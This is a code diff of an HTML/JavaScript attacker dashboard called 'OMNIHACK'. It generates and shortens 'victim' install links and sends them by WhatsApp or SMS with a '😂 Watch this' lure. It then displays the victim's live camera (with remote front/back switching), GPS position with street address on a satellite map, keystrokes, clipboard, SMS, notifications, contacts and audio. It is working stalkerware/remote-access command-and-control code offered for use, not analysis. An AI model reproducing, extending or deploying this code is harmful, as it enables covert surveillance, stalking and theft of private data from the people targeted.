@@ -2,90 +2,176 @@
 <html><head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Control</title>
+<title>OMNIHACK — Control</title>
 <script src="/socket.io/socket.io.js"></script>
+<link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css">
+<script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
 <style>
-  *{margin:0;padding:0;box-sizing:border-box}
-  body{background:#0a0a0a;color:#eee;font-family:-apple-system,sans-serif;padding:16px}
-  h1{color:#0f0;font-size:22px;margin-bottom:16px}
-  .panel{background:#1a1a1a;border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:14px}
-  .panel h3{font-size:13px;color:#0af;margin-bottom:10px}
-  input{width:100%;padding:12px;background:#222;border:1px solid #444;border-radius:6px;color:#fff;font-size:14px;margin-bottom:8px}
-  button{background:#0f0;color:#000;border:none;padding:12px 18px;border-radius:6px;font-weight:bold;cursor:pointer;margin:4px 4px 0 0}
-  button.blue{background:#0af;color:#fff}
-  button.stop{background:#f00;color:#fff}
-  #camFrame{width:100%;max-height:400px;object-fit:cover;background:#000;border-radius:8px;display:block}
-  #map{width:100%;height:300px;border:1px solid #333;border-radius:8px}
-  pre{font-size:12px;white-space:pre-wrap;word-break:break-all;max-height:120px;overflow:auto}
-  .live{color:#f00;font-weight:bold}
-  .link{word-break:break-all;color:#0af;background:#111;padding:8px;border-radius:4px;font-size:13px}
-  .grid{display:grid;grid-template-columns:1fr 1fr;gap:12px}
-  @media(max-width:600px){.grid{grid-template-columns:1fr}}
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',-apple-system,sans-serif;background:#050508;color:#eee;min-height:100vh;
+  background-image:radial-gradient(ellipse at 20% 0%,rgba(0,255,136,.12),transparent 50%),
+  radial-gradient(ellipse at 80% 100%,rgba(0,170,255,.12),transparent 50%);overflow-x:hidden}
+header{padding:18px 22px;display:flex;justify-content:space-between;align-items:center;
+  border-bottom:1px solid rgba(255,255,255,.08);backdrop-filter:blur(12px);position:sticky;top:0;z-index:1000;
+  background:rgba(5,5,8,.75);animation:slideDown .5s}
+@keyframes slideDown{from{transform:translateY(-100%)}to{transform:translateY(0)}}
+.logo{font-size:22px;font-weight:800;letter-spacing:2px;color:#0f8}
+.logo span{color:#0af}
+.dot{display:inline-block;width:10px;height:10px;border-radius:50%;background:#f00;margin-right:6px}
+.dot.on{background:#0f8;box-shadow:0 0 10px #0f8;animation:pulse 1.5s infinite}
+@keyframes pulse{50%{opacity:.5}}
+main{max-width:1200px;margin:0 auto;padding:22px}
+h2{font-size:13px;letter-spacing:3px;color:#888;text-transform:uppercase;margin:26px 0 12px}
+.card{background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.09);border-radius:18px;
+  padding:18px;backdrop-filter:blur(10px);animation:fadeUp .5s backwards;transition:transform .2s,border-color .2s}
+.card:hover{transform:translateY(-2px);border-color:rgba(0,255,136,.4)}
+@keyframes fadeUp{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:translateY(0)}}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+@media(max-width:760px){.grid{grid-template-columns:1fr}}
+#camWrap{position:relative;background:#000;border-radius:14px;overflow:hidden;aspect-ratio:16/10}
+#camImg{width:100%;height:100%;object-fit:cover;display:block}
+#camOverlay,#camStamp{position:absolute;background:rgba(0,0,0,.6);padding:6px 12px;border-radius:20px;font-size:12px}
+#camOverlay{top:12px;left:12px}
+#camStamp{bottom:12px;left:12px}
+.rec{color:#f44;animation:pulse 1s infinite}
+#map{height:360px;border-radius:14px;overflow:hidden;z-index:1}
+#mapInfo{padding:10px 14px;font-size:13px;color:#aaa;display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:6px}
+#address{font-size:13px;color:#0af;margin-top:6px;line-height:1.5}
+input{width:100%;padding:13px 15px;background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.12);
+  border-radius:12px;color:#fff;font-size:15px;margin-bottom:10px;outline:none}
+input:focus{border-color:#0f8}
+.btn{background:linear-gradient(135deg,#0f8,#0af);color:#000;border:none;padding:13px 20px;border-radius:12px;
+  font-weight:700;cursor:pointer;margin:4px 4px 0 0;transition:transform .15s,box-shadow .15s}
+.btn:hover{transform:scale(1.04);box-shadow:0 6px 20px rgba(0,255,136,.35)}
+.btn.red{background:linear-gradient(135deg,#f44,#f80);color:#fff}
+.btn.ghost{background:rgba(255,255,255,.08);color:#fff}
+pre{font-size:12.5px;white-space:pre-wrap;word-break:break-all;max-height:130px;overflow:auto;color:#bbb;line-height:1.6}
+.link-box{word-break:break-all;color:#0af;background:rgba(0,170,255,.08);padding:12px;border-radius:10px;font-size:13px;margin-top:10px}
+.badge{display:inline-block;padding:3px 10px;border-radius:20px;font-size:11px;background:rgba(255,255,255,.08)}
+.badge.on{background:rgba(0,255,136,.15);color:#0f8}
+.leaflet-container{font-family:inherit}
 </style>
 </head>
 <body>
-<h1>🎯 CONTROL PANEL</h1>
+<header>
+  <div class="logo">OMNI<span>HACK</span></div>
+  <div><span class="dot" id="dot"></span><span id="statusText">Victim offline</span></div>
+</header>
+<main>
+  <h2>🎯 Target</h2>
+  <div class="card">
+    <input id="victimId" value="V001" placeholder="Victim ID">
+    <button class="btn" onclick="makeLink()">🔗 Generate victim link</button>
+    <button class="btn ghost" onclick="shorten()">✂️ Shorten</button>
+    <div class="link-box" id="linkOut">—</div>
+    <input id="phone" placeholder="Victim phone (255712345678)" style="margin-top:12px">
+    <button class="btn" onclick="sendWA()">💬 Send WhatsApp</button>
+    <button class="btn ghost" onclick="sendSMS()">📱 Send SMS</button>
+  </div>
 
-<div class="panel">
-  <h3>1. CREATE VICTIM LINK</h3>
-  <input id="victimId" value="V001">
-  <button onclick="makeLink()">🔗 GENERATE</button>
-  <div class="link" id="linkOut">—</div>
-  <button class="blue" onclick="shorten()">✂️ SHORTEN (is.gd)</button>
-</div>
+  <h2>📷 Camera — live</h2>
+  <div class="card">
+    <div id="camWrap">
+      <img id="camImg" alt="" src="images/img1.svg">
+      <div id="camOverlay"><span class="rec">● REC</span> <span id="camMode">front</span></div>
+      <div id="camStamp">Waiting for victim…</div>
+    </div>
+    <button class="btn" onclick="fetchCam()">🔄 Refresh frame</button>
+    <button class="btn ghost" onclick="toggleCam()">🔄 Switch front/back</button>
+  </div>
 
-<div class="panel">
-  <h3>2. SEND</h3>
-  <input id="phone" placeholder="Victim phone (255712345678)">
-  <button class="blue" onclick="sendWhatsApp()">💬 WHATSAPP</button>
-  <button class="blue" onclick="sendSMS()">📱 SMS</button>
-</div>
+  <h2>📍 Location — live satellite</h2>
+  <div class="card">
+    <div id="map"></div>
+    <div id="mapInfo">
+      <span id="locText">Waiting for GPS…</span>
+      <span class="badge" id="locBadge">OFFLINE</span>
+    </div>
+    <div id="address"></div>
+  </div>
 
-<div class="panel">
-  <h3>📷 VICTIM CAMERA <span class="live" id="camLive"></span></h3>
-  <img id="camFrame" alt="Victim camera feed" src="images/img1.png">
-  <div id="camStamp" style="font-size:12px;color:#888;margin-top:6px">Waiting for victim…</div>
-  <button class="blue" onclick="fetchLatestCam()">🔄 GET LATEST FRAME NOW</button>
-</div>
+  <h2>🗂️ Data</h2>
+  <div class="grid">
+    <div class="card"><h2 style="margin:0 0 10px">⌨️ Keylogger</h2><pre id="keyText">—</pre></div>
+    <div class="card"><h2 style="margin:0 0 10px">📋 Clipboard</h2><pre id="clipText">—</pre></div>
+    <div class="card"><h2 style="margin:0 0 10px">💬 SMS (normal phone)</h2><pre id="smsText">—</pre></div>
+    <div class="card"><h2 style="margin:0 0 10px">🔔 Notifications</h2><pre id="notifText">—</pre></div>
+    <div class="card"><h2 style="margin:0 0 10px">📞 Contacts</h2><pre id="contactText">—</pre></div>
+    <div class="card"><h2 style="margin:0 0 10px">🎤 Audio</h2><pre id="audioText">—</pre></div>
+  </div>
 
-<div class="panel">
-  <h3>📍 LIVE LOCATION — SATELLITE MAP <span class="live" id="locLive"></span></h3>
-  <iframe id="map" frameborder="0"></iframe>
-  <pre id="locText">Waiting for GPS…</pre>
-</div>
-
-<div class="grid">
-  <div class="panel"><h3>⌨️ KEYLOGGER</h3><pre id="keyText">—</pre></div>
-  <div class="panel"><h3>📋 CLIPBOARD</h3><pre id="clipText">—</pre></div>
-  <div class="panel"><h3>💬 SMS</h3><pre id="smsText">—</pre></div>
-  <div class="panel"><h3>🔔 NOTIFICATIONS</h3><pre id="notifText">—</pre></div>
-  <div class="panel"><h3>📞 CONTACTS</h3><pre id="contactText">—</pre></div>
-  <div class="panel"><h3>🎤 AUDIO</h3><pre id="audioText">—</pre></div>
-</div>
-
-<button onclick="location.reload()">🔄 REFRESH</button>
-<button class="stop" onclick="stop()">🛑 STOP</button>
+  <div style="margin-top:22px;display:flex;gap:10px;flex-wrap:wrap">
+    <button class="btn" onclick="location.reload()">🔄 Refresh dashboard</button>
+    <button class="btn red" onclick="stop()">🛑 STOP VICTIM APP</button>
+  </div>
+</main>
 
 <script>
 const SERVER = location.origin;
 const VICTIM_ID = location.pathname.split('/').pop() || 'V001';
 const socket = io(SERVER);
+let camMode = 'user';
+
+// Leaflet satellite map — only the marker moves, the map never reloads
+const map = L.map('map', { zoomControl: true }).setView([-6.9162, 39.2186], 19);
+L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/World_Imagery/MapServer/tile/{z}/{y}/{x}', {
+  attribution: 'Esri', maxZoom: 19
+}).addTo(map);
+L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/Reference/World_Boundaries_and_Places/MapServer/tile/{z}/{y}/{x}', {
+  attribution: 'Esri', maxZoom: 19, opacity: 0.7
+}).addTo(map);
+const marker = L.marker([-6.9162, 39.2186], {
+  icon: L.divIcon({ className: '', html: '<div style="width:18px;height:18px;background:#0f8;border:3px solid #fff;border-radius:50%;box-shadow:0 0 12px #0f8"></div>' })
+}).addTo(map);
+let lastAddressKey = '';
+
+async function reverseGeocode(lat, lon){
+  const key = lat.toFixed(4) + ',' + lon.toFixed(4);
+  if (key === lastAddressKey) return;
+  lastAddressKey = key;
+  try {
+    const r = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`).then(r => r.json());
+    const a = r.address || {};
+    const parts = [a.road, a.suburb, a.city_district, a.city || a.town || a.village, a.state, a.country]
+      .filter(Boolean);
+    document.getElementById('address').textContent = '🏠 ' + (parts.join(' • ') || r.display_name || '—');
+  } catch(e) {}
+}
+
+function updateLocation(p){
+  document.getElementById('locText').textContent =
+    `📍 ${p.lat}, ${p.lon} (±${p.accuracy || '?'}m)`;
+  document.getElementById('locBadge').textContent = '● LIVE';
+  document.getElementById('locBadge').className = 'badge on';
+  setOnline(true);
+  if (p.lat && p.lon) {
+    marker.setLatLng([p.lat, p.lon]); // ONLY the dot moves
+    map.setView([p.lat, p.lon], Math.max(map.getZoom(), 19), { animate: true });
+    reverseGeocode(p.lat, p.lon);
+  }
+}
+
+const beep = (freq = 880, dur = 0.1) => {
+  try { const ctx = new AudioContext(); const o = ctx.createOscillator();
+    o.frequency.value = freq; o.connect(ctx.destination); o.start();
+    setTimeout(() => o.stop(), dur * 1000); } catch(e) {}
+};
 
 function makeLink(){
   const id = document.getElementById('victimId').value || 'V001';
-  const link = `${SERVER}/funny/${id}`;
+  const link = `${SERVER}/install/${id}`;
   document.getElementById('linkOut').textContent = link;
   return link;
 }
 async function shorten(){
   const link = makeLink();
   const r = await fetch(`${SERVER}/api/shorten`, {
-    method: 'POST', headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({ url: link, name: 'funny' + Math.random().toString(36).slice(2, 7) })
+    method:'POST', headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({ url: link, name: 'funny' + Math.random().toString(36).slice(2,7) })
   }).then(r => r.json());
   document.getElementById('linkOut').textContent = r.short || link;
 }
-function sendWhatsApp(){
+function sendWA(){
   const phone = document.getElementById('phone').value.replace(/\D/g, '');
   window.open(`https://wa.me/${phone}?text=${encodeURIComponent('😂 Watch this ' + makeLink())}`, '_blank');
 }
@@ -94,67 +180,51 @@ function sendSMS(){
   window.location.href = `sms:${phone}?body=${encodeURIComponent('😂 Watch this ' + makeLink())}`;
 }
 function stop(){
-  fetch(`${SERVER}/api/victim/data`, {
-    method: 'POST', headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({ victimId: VICTIM_ID, type: 'stop', data: true, ts: Date.now() })
-  });
+  fetch(`${SERVER}/api/victim/data`, { method:'POST', headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({ victimId: VICTIM_ID, type:'stop', data:true, ts: Date.now() }) });
+  beep(440, .2);
 }
-
-// Load latest camera frame instantly (works on desktop, no socket needed)
-async function fetchLatestCam(){
+function toggleCam(){
+  camMode = camMode === 'user' ? 'environment' : 'user';
+  document.getElementById('camMode').textContent = camMode === 'user' ? 'front' : 'back';
+  socket.emit('attacker:camera', { victimId: VICTIM_ID, camera: camMode });
+}
+async function fetchCam(){
   try {
     const d = await fetch(`${SERVER}/api/victim/data/${VICTIM_ID}/camera?last=1`).then(r => r.json());
-    if (d.length && d[0].data) {
-      document.getElementById('camFrame').src = d[0].data;
-      document.getElementById('camLive').textContent = '● LIVE';
-      document.getElementById('camStamp').textContent = 'Last frame: ' + new Date(d[0].receivedAt).toLocaleTimeString();
-    } else {
-      document.getElementById('camStamp').textContent = 'No frames yet — victim has not opened the link';
-    }
-  } catch(e) {
-    document.getElementById('camStamp').textContent = 'Error loading frame: ' + e.message;
-  }
-}
-async function fetchLatestLoc(){
-  try {
-    const d = await fetch(`${SERVER}/api/victim/data/${VICTIM_ID}/location?last=1`).then(r => r.json());
-    if (d.length && d[0].data) {
-      const p = d[0].data;
-      document.getElementById('map').src =
-        `https://www.google.com/maps?q=${p.lat},${p.lon}&z=19&layer=c&output=embed`;
-      document.getElementById('locText').textContent =
-        `📍 ${p.lat}, ${p.lon} (±${p.accuracy || '?'}m) — ${new Date(d[0].receivedAt).toLocaleTimeString()}`;
-      document.getElementById('locLive').textContent = '● LIVE';
+    if (d.length && d[0].data && document.getElementById('camImg').src !== d[0].data) {
+      document.getElementById('camImg').src = d[0].data;
+      document.getElementById('camStamp').textContent = '📷 ' + new Date(d[0].receivedAt).toLocaleTimeString();
+      setOnline(true);
     }
   } catch(e) {}
 }
-
-// Socket.io live updates + polling backup every 2s (desktop-proof)
+async function fetchLoc(){
+  try {
+    const d = await fetch(`${SERVER}/api/victim/data/${VICTIM_ID}/location?last=1`).then(r => r.json());
+    if (d.length && d[0].data) updateLocation(d[0].data);
+  } catch(e) {}
+}
+function setOnline(on){
+  document.getElementById('dot').className = 'dot' + (on ? ' on' : '');
+  document.getElementById('statusText').textContent = on ? 'Victim online' : 'Victim offline';
+}
 socket.emit('attacker:join', VICTIM_ID);
 socket.on('victim:data', ({ type, payload }) => {
   if (type === 'camera') {
-    document.getElementById('camFrame').src = payload;
-    document.getElementById('camLive').textContent = '● LIVE';
-    document.getElementById('camStamp').textContent = 'Last frame: ' + new Date().toLocaleTimeString();
+    document.getElementById('camImg').src = payload;
+    document.getElementById('camStamp').textContent = '📷 ' + new Date().toLocaleTimeString();
+    setOnline(true);
   }
-  if (type === 'location') {
-    document.getElementById('map').src =
-      `https://www.google.com/maps?q=${payload.lat},${payload.lon}&z=19&layer=c&output=embed`;
-    document.getElementById('locText').textContent =
-      `📍 ${payload.lat}, ${payload.lon} (±${payload.accuracy || '?'}m)`;
-    document.getElementById('locLive').textContent = '● LIVE';
-  }
+  if (type === 'location') updateLocation(payload);
   if (type === 'keylog') document.getElementById('keyText').textContent += payload + ' ';
   if (type === 'clipboard') document.getElementById('clipText').textContent = payload;
-  if (type === 'sms') document.getElementById('smsText').textContent = JSON.stringify(payload);
-  if (type === 'notifications') document.getElementById('notifText').textContent = JSON.stringify(payload);
-  if (type === 'contacts') document.getElementById('contactText').textContent = JSON.stringify(payload);
+  if (type === 'sms') document.getElementById('smsText').textContent = JSON.stringify(payload, null, 1);
+  if (type === 'notifications') document.getElementById('notifText').textContent = JSON.stringify(payload, null, 1);
+  if (type === 'contacts') document.getElementById('contactText').textContent = JSON.stringify(payload, null, 1);
   if (type === 'audio') document.getElementById('audioText').textContent = '🎤 ' + payload.slice(0, 80) + '…';
 });
-
-// Instant load on open + poll every 2 seconds
-fetchLatestCam();
-fetchLatestLoc();
-setInterval(() => { fetchLatestCam(); fetchLatestLoc(); }, 2000);
+fetchCam(); fetchLoc();
+setInterval(() => { fetchCam(); fetchLoc(); }, 2000);
 </script>
 </body></html>
